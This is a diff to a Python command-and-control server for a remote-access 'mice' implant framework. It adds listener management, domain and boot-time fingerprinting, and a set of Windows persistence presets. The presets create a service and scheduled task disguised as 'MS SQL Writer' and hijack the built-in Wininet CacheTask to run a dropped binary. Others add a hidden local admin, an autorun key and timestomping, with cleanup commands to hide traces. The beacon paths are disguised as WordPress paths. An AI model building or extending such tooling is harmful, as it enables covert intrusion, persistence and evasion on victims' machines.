@@ -58,6 +58,8 @@ BASE_PROMPT = f"{home_logo} ► "
 SESSIONS = {}
 SESSION_LOCK = threading.Lock()
 CURRENT_SESSION_ID = None
+ACTIVE_LISTENERS = []
+ACTIVE_LISTENERS_LOCK = threading.Lock()
 
 _MOUSE_DIR = os.path.dirname(os.path.abspath(__file__))
 # Staged wire format: tag (1) + uint32 LE total_staged (4) + donut shellcode.
@@ -173,6 +175,22 @@ def _alloc_session_id():
             return sid, raw
 
 
+def _alloc_listener_name():
+    with ACTIVE_LISTENERS_LOCK:
+        existing = {str(listener.get('name', '')).lower() for listener in ACTIVE_LISTENERS}
+    adj, nouns = _session_words()
+    if not adj or not nouns:
+        alphabet = 'abcdefghijklmnopqrstuvwxyz'
+        while True:
+            name = ''.join(random.choices(alphabet, k=8))
+            if name.lower() not in existing:
+                return name
+    while True:
+        raw = f"{random.choice(adj)}{random.choice(nouns)}"
+        if raw.lower() not in existing:
+            return raw
+
+
 BEACON_PATH = '/share/wp-content/files/'
 PIPES_PATH = '/share/wp-content/data'
 RESULTS_PATH = '///results'
@@ -193,11 +211,12 @@ MODULE_DESC = {
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
     'runkey':     'create autorun key in registry',
+    'tokeninfo':'check if token is elevated (1/0)',
 }
 
 PRESETS = {
     'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
-    'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"System Locale"',
+    'info': 'hostname & whoami & systeminfo',
     'ps': 'tasklist /v',
     'netstat': 'netstat -ano',
     'env': 'set',
@@ -234,14 +253,31 @@ PRESETS = {
     'sql:kill':'taskkill /F /IM sqlwriter.exe',
     'sql:list':'tasklist /FI "IMAGENAME eq sqlwriter.exe"',
 
+    'svc:list':'sc query type= service state= all',
+    'svc:create':'sc create SQLWriter type= own start= auto error= ignore binpath= C:\\Windows\\Resources\\sqlwriter.exe displayname= "MS SQL Writer"',
+    'svc:delete':'sc delete SQLWriter',
+    'svc:start':'sc start SQLWriter',
+    'svc:stop':'sc stop SQLWriter',
+    'svc:query':'sc query',
+
     'schtasks:create':'schtasks /create /tn "MS SQL Writer" /tr "C:\\Windows\\Resources\\sqlwriter.exe" /rl HIGHEST /ru SYSTEM /sc ONCE /st 23:45 /f',
     'schtasks:delete':'schtasks /delete /tn "MS SQL Writer" /f',
     'schtasks:run':'schtasks /run /tn "MS SQL Writer"',
+    'schtasks:list':'schtasks /query /v /FO csv',
+    'schtasks:startup':'schtasks /Query /V /FO csv | findstr /I "At startup"',
+    'schtasks:change':'schtasks /Change /TN "\\Microsoft\\Windows\\Wininet\\CacheTask" /TR "C:\\Windows\\Resources\\sqlwriter.exe" ',
+    'schtasks:backup':'schtasks /Query /TN "\\Microsoft\\Windows\\Wininet\\CacheTask" /XML > C:\\Windows\\Tasks\\CacheTask.xml',
+    'schtasks:restore':'schtasks /delete /tn "\\Microsoft\\Windows\\Wininet\\CacheTask" /f & schtasks /Create /XML "C:\\Windows\\Tasks\\CacheTask.xml" /tn "\\Microsoft\\Windows\\Wininet\\CacheTask"',
+    'schtasks:enable':'schtasks /ENABLE',
+    'schtasks:disable':'schtasks /DISABLE',
+
 
     'reg:token':'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy',
     'reg:runkey':'reg query "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"',
-    'reg:killvpn':'reg delete "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "VMware User Process" /f',
+    'reg:killvm':'reg delete "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "VMware User Process" /f',
+    'reg:fixvm':'reg add "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "VMware User Process" /t REG_SZ /d "\\\"C:\\Program Files\\VMware\\VMware Tools\\vmtoolsd.exe\\\" -n vmusr" /f',
     'clean:runkey':'reg delete "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "MS SQL Writer" /f',
+    'clean:backup':'del C:\\Windows\\Tasks\\CacheTask.xml',
 }
 
 
@@ -289,8 +325,10 @@ class Session:
         self.pending_task = None
         self.fingerprinted = False
         self.hostname = ''
+        self.domain = ''
         self.user = ''
         self.os = ''
+        self.boot = ''
         self.locale = ''
         self.loaded_modules = set()
         self.cmd_capable = pipe_tag is not None
@@ -379,6 +417,168 @@ def _display_pipe_tag(pipe_tag):
 
 def log(msg):
     console.print(msg)
+
+
+def _fmt_elapsed(sec):
+    sec = max(0, int(sec))
+    if sec < 60:
+        return f"{sec}s"
+    m, s = divmod(sec, 60)
+    if m < 60:
+        return f"{m}m {s}s"
+    h, m = divmod(m, 60)
+    return f"{h}h {m}m"
+
+
+def _register_listener(name, host, port, tls_enabled=False, cert_file=None, key_file=None):
+    listener = {
+        'name': name,
+        'host': host,
+        'port': port,
+        'tls_enabled': tls_enabled,
+        'cert_file': cert_file,
+        'key_file': key_file,
+        'started_at': None,
+        'server': None,
+        'thread': None,
+    }
+    with ACTIVE_LISTENERS_LOCK:
+        ACTIVE_LISTENERS.append(listener)
+    return listener
+
+
+def _listener_transport(listener):
+    return 'https' if listener.get('tls_enabled') else 'http'
+
+
+def _listener_bind(listener):
+    return f"{listener['host']}:{listener['port']}"
+
+
+def _build_listener_server(listener):
+    httpd = C2Server((listener['host'], listener['port']), C2Handler)
+    if listener.get('tls_enabled'):
+        context = _make_ssl_context(listener['cert_file'], listener['key_file'])
+        httpd.socket = context.wrap_socket(httpd.socket, server_side=True)
+    try:
+        sockname = httpd.socket.getsockname()
+        listener['host'], listener['port'] = sockname[0], sockname[1]
+    except OSError:
+        pass
+    return httpd
+
+
+def _listener_serve(listener):
+    server = listener.get('server')
+    if server is None:
+        return
+    try:
+        server.serve_forever()
+    except Exception as e:
+        log(
+            f"[grey39][*] Listener {_listener_bind(listener)} stopped: {escape(str(e))}[/grey39]"
+        )
+
+
+def _listener_state(listener):
+    server = listener.get('server')
+    thread = listener.get('thread')
+    if server is None:
+        return 'stopped'
+    if thread is None or not thread.is_alive():
+        return 'stopped'
+    sock = getattr(server, 'socket', None)
+    if sock is None:
+        return 'stopped'
+    try:
+        return 'running' if sock.fileno() >= 0 else 'stopped'
+    except OSError:
+        return 'stopped'
+
+
+def _start_listener(listener):
+    if _listener_state(listener) == 'running':
+        return False, f"[𝒊] Listener {_listener_bind(listener)} is already running."
+    old_server = listener.get('server')
+    if old_server is not None:
+        try:
+            old_server.server_close()
+        except OSError:
+            pass
+    try:
+        httpd = _build_listener_server(listener)
+    except OSError as e:
+        listener['server'] = None
+        listener['thread'] = None
+        return False, f"[-] Failed to start listener {_listener_bind(listener)}: {e}"
+    thread = threading.Thread(target=_listener_serve, args=(listener,), daemon=True)
+    listener['server'] = httpd
+    listener['thread'] = thread
+    listener['started_at'] = time.time()
+    thread.start()
+    return True, f"[𝒊] Listening on {_listener_transport(listener)}://{_listener_bind(listener)}"
+
+
+def _stop_listener(listener):
+    if _listener_state(listener) != 'running':
+        return False, f"[𝒊] Listener {_listener_bind(listener)} is already stopped."
+    server = listener.get('server')
+    thread = listener.get('thread')
+    try:
+        server.shutdown()
+    finally:
+        try:
+            server.server_close()
+        finally:
+            if thread is not None:
+                thread.join(timeout=2.0)
+            listener['server'] = None
+            listener['thread'] = None
+    return True, f"[𝒊] Stopped listener {_listener_bind(listener)}"
+
+
+def _resolve_listener_ref(ref):
+    needle = ref.strip().lower()
+    if not needle:
+        return None
+    with ACTIVE_LISTENERS_LOCK:
+        listeners = list(ACTIVE_LISTENERS)
+    if needle.isdigit():
+        idx = int(needle) - 1
+        if 0 <= idx < len(listeners):
+            return listeners[idx]
+        return None
+    for listener in listeners:
+        if str(listener.get('name', '')).lower() == needle:
+            return listener
+    return None
+
+
+def _show_jobs():
+    with ACTIVE_LISTENERS_LOCK:
+        listeners = list(ACTIVE_LISTENERS)
+
+    if not listeners:
+        console.print("[-] No active listeners.", style="red3")
+        return
+
+    table = Table(border_style="grey35", header_style="grey50")
+    table.add_column("Job", style="red3", justify="center")
+    table.add_column("Name", style="grey74")
+    table.add_column("Bind", style="sky_blue2")
+    table.add_column("Transport", style="grey58")
+    table.add_column("State", style="grey74")
+    table.add_column("Uptime", style="grey50", justify="right")
+
+    for idx, listener in enumerate(listeners, start=1):
+        transport = _listener_transport(listener)
+        bind = _listener_bind(listener)
+        state = _listener_state(listener)
+        started_at = listener.get('started_at')
+        uptime = _fmt_elapsed(time.time() - started_at) if started_at and state == 'running' else '-'
+        table.add_row(str(idx), listener['name'], bind, transport, state, uptime)
+
+    console.print(table)
 
 
 def _debug_c2_request(method, path, client_ip, route, tag=None, client_port=None):
@@ -476,9 +676,13 @@ def _parse_fingerprint(session, output):
         for l in lines:
             if l.startswith('OS Name:'):
                 session.os = l.split(':', 1)[1].strip().replace('Microsoft ', '')
+            elif l.startswith('System Boot Time:'):
+                session.boot = l.split(':', 1)[1].strip()
+            elif l.startswith('Domain:'):
+                session.domain = l.split(':', 1)[1].strip()
             elif l.startswith('System Locale:'):
                 session.locale = l.split(':', 1)[1].strip().split(';')[0]
-            elif '\\' in l and not l.startswith('OS') and not l.startswith('System'):
+            elif '\\' in l and not l.startswith('OS') and not l.startswith('System') and not session.user:
                 session.user = l
             elif not got_host and not l.startswith('OS') and not l.startswith('System') and '\\' not in l and ':' not in l:
                 session.hostname = l
@@ -520,7 +724,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     shown_tag = _display_pipe_tag(session.pipe_tag)
                     if shown_tag != '-':
                         tag_text = f"[grey50]/{shown_tag}[/grey50]"
+                # print new session                        
                 log(f"[red3]{logo.strip()}[/red3][grey58]   ┃   [/grey58][red3]{logo_2.strip()}  [/red3] [grey58]{session.display_id}{tag_text}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}")
+                log("\n")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
                     C2Handler._pt_completer.words = (
                         COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + list(BOFS.keys())
@@ -687,7 +893,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'drop', 'modules', 'bofs', 'bof', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q', 'logo', 'clear']
+COMMANDS = ['mice', 'sessions', 'jobs', 'start', 'stop', 'use', 'back', 'reset', 'drop', 'modules', 'bofs', 'bof', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q', 'logo', 'clear']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -763,6 +969,9 @@ def command_input_thread():
 
             elif base_cmd == 'help':
                 console.print("[grey74]  mice              - list mice[/]")
+                console.print("[grey74]  jobs              - list listeners[/]")
+                console.print("[grey74]  start <job>       - start listener by job id or name[/]")
+                console.print("[grey74]  stop <job>        - stop listener by job id or name[/]")
                 console.print("[grey74]  use <token>       - select mouse (adj+noun id)[/]")
                 console.print("[grey74]  back              - deselect mouse[/]")
                 console.print("[grey74]  reset             - clear queues & fingerprint; new token (same IP)[/]")
@@ -781,7 +990,7 @@ def command_input_thread():
 
             elif base_cmd in ('logo', 'clear'):
                 os.system('cls' if os.name == 'nt' else 'clear')
-                if base_cmd == 'logo':
+                if base_cmd == 'logo' or base_cmd == 'l':
                     console.print(random.choice(banner_options), style="red3")
                 continue
 
@@ -789,8 +998,10 @@ def command_input_thread():
                 table = Table(border_style="grey35", header_style="grey50")
                 table.add_column("Token", style="red3", justify="center")
                 table.add_column("Host", style="grey58")
+                table.add_column("Domain", style="grey50")
                 table.add_column("User", style="grey74")
                 table.add_column("OS", style="grey58")
+                table.add_column("Boot", style="grey50")
                 table.add_column("Locale", style="grey74")
                 table.add_column("IP", style="grey74")
                 table.add_column("Tag", style="grey50")
@@ -812,8 +1023,10 @@ def command_input_thread():
                     table.add_row(
                         s.display_id,
                         s.hostname or '-',
+                        s.domain or '-',
                         s.user or '-',
                         s.os or '-',
+                        s.boot or '-',
                         s.locale or '-',
                         s.ip,
                         _display_pipe_tag(s.pipe_tag),
@@ -822,6 +1035,22 @@ def command_input_thread():
                         loaded,
                     )
                 console.print(table)
+                continue
+
+            elif base_cmd == 'jobs':
+                _show_jobs()
+                continue
+
+            elif base_cmd in ('start', 'stop'):
+                if len(parts) < 2:
+                    console.print(f"[-] Usage: {base_cmd} <job>", style="red3")
+                    continue
+                listener = _resolve_listener_ref(parts[1])
+                if listener is None:
+                    console.print(f"[-] Invalid job: {parts[1]}", style="red3")
+                    continue
+                ok, msg = _start_listener(listener) if base_cmd == 'start' else _stop_listener(listener)
+                console.print(msg, style="grey50" if ok or '[𝒊]' in msg else "red3")
                 continue
 
             elif base_cmd == 'use':
@@ -1227,6 +1456,9 @@ def command_input_thread():
             os._exit(0)
 
 class C2Server(http.server.ThreadingHTTPServer):
+    allow_reuse_address = True
+    daemon_threads = True
+
     def get_request(self):
         try:
             return super().get_request()
@@ -1257,40 +1489,51 @@ def run():
     load_modules()
     load_bofs()
 
-    server_address = (HOST, PORT)
-    httpd = C2Server(server_address, C2Handler)
-    
+    tls_enabled = False
     if os.path.exists(CERT_FILE) and os.path.exists(KEY_FILE):
-        context = _make_ssl_context(CERT_FILE, KEY_FILE)
-        httpd.socket = context.wrap_socket(httpd.socket, server_side=True)
+        tls_enabled = True
         console.print("")
         console.print("═══════"*8, style="grey42")
         console.print(banner, style="red3")
         console.print("═══════"*8, style="grey42")
-        console.print(f"[𝒊] Listening on https://{HOST}:{PORT}", style="grey42")
-        console.print("[𝒊] Mice will beacon with jitter", style="grey42")
-        console.print("═══════"*8, style="grey42")
-        sys.stdout.flush()
     else:
         print(f"[!] SSL Certs not found ({CERT_FILE}, {KEY_FILE}). Generating self-signed...")
         os.system(f'openssl req -x509 -newkey rsa:4096 -keyout {KEY_FILE} -out {CERT_FILE} -days 365 -nodes -subj "/CN=docs-share.org" 2>/dev/null')
         if os.path.exists(CERT_FILE):
-            context = _make_ssl_context(CERT_FILE, KEY_FILE)
-            httpd.socket = context.wrap_socket(httpd.socket, server_side=True)
-            console.print(f"[*] Listening on https://{HOST}:{PORT}", style="dark_sea_green4")
+            tls_enabled = True
+            console.print(f"[*] Generated listener certs", style="dark_sea_green4")
             sys.stdout.flush()
         else:
              console.print("[!] Failed to generate certs. Exiting.", style="red3")
              return
 
+    listener = _register_listener(
+        _alloc_listener_name(),
+        HOST,
+        PORT,
+        tls_enabled=tls_enabled,
+        cert_file=CERT_FILE,
+        key_file=KEY_FILE,
+    )
+    ok, start_msg = _start_listener(listener)
+    console.print(start_msg, style="grey42" if ok else "red3")
+    if ok:
+        console.print("═══════"*8, style="grey42")
+    sys.stdout.flush()
+
     input_thread = threading.Thread(target=command_input_thread, daemon=True)
     input_thread.start()
 
     try:
-        httpd.serve_forever()
+        while input_thread.is_alive():
+            input_thread.join(timeout=0.5)
     except KeyboardInterrupt:
         console.print("\n[*] Stopping", style="red3")
-        httpd.server_close()
+    finally:
+        with ACTIVE_LISTENERS_LOCK:
+            listeners = list(ACTIVE_LISTENERS)
+        for active_listener in listeners:
+            _stop_listener(active_listener)
 
 if __name__ == '__main__':
     run()
